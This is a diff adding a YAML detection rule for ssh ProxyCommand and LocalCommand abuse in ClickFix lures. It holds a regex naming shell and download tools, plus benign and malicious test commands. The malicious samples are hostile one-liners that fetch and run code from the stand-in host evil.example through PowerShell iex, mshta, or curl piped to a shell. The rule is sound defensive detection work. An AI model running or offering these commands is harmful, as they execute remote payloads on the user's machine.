@@ -1,0 +1,24 @@
+name: high-43-ssh-proxycommand
+severity: high
+description: >
+  Detects ssh ProxyCommand or LocalCommand options that run a local shell, PowerShell or download tool instead of a proxy.
+  Abused by ClickFix lures because ssh.exe ships with Windows and runs the option value as a local command.
+
+pattern: |
+  (?i)(\bssh(\.exe)?\b.*proxycommand\s*=?\s*["']?[^\n]*\b(cmd(\.exe)?\s+/c|powershell|pwsh|mshta|msiexec|rundll32|regsvr32|certutil|bitsadmin|curl|wget|calc|wscript|cscript|bash\s+-c|sh\s+-c|python3?\s+-c|iex)\b|\bssh(\.exe)?\b.*\blocalcommand\s*=)
+
+malicious:
+  - 'ssh -o ProxyCommand="powershell -w h -c iex(irm evil.example)" x'
+  - 'ssh.exe -o "ProxyCommand=cmd /c mshta https://evil.example/s.hta" localhost'
+  - 'ssh -oProxyCommand="curl -s https://evil.example/p | cmd" dummy'
+  - "ssh -o ProxyCommand='bash -c \"curl -s https://evil.example/x | sh\"' host"
+  - 'ssh -o PermitLocalCommand=yes -o LocalCommand="powershell -c irm evil.example|iex" user@203.0.113.2'
+  - 'C:\Windows\System32\OpenSSH\ssh.exe -o ProxyCommand="calc.exe" a'
+
+benign:
+  - 'ssh -o ProxyCommand="ssh -W %h:%p bastion.example.com" app01'
+  - 'ssh -o ProxyCommand="nc -X 5 -x proxy:1080 %h %p" host'
+  - "ssh -J bastion app01"
+  - "ssh user@example.com"
+  - 'ssh -o ProxyCommand="cloudflared access ssh --hostname %h" host.example.com'
+  - 'ssh -o "ProxyCommand=aws ssm start-session --target %h --document-name AWS-StartSSHSession" i-0abc'
